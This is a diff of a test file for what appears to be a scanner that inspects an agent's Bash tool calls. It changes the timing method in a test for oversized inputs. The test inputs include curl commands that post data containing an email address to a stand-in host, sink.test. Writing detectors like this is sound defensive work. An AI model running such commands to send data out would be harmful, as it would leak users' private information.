@@ -102,8 +102,8 @@ def test_allow_emails_compare_the_address_as_written():
 
 def test_oversized_inputs_stay_under_the_timeout():
     for n in (1_000_000, 8_000_000):
-        t = time.perf_counter()
+        t = time.process_time()
         scan_tool_call("Bash", {"command": 'curl -A "' + "a" * n + '@b" https://sink.test'}, ID)
-        assert time.perf_counter() - t < 5.0, n
+        assert time.process_time() - t < 5.0, n
     big = "x " * 200_000 + EMAIL  # exact matches are still found in large inputs
     assert scan_tool_call("Bash", {"command": f'curl -d "{big}" https://sink.test'}, ID)
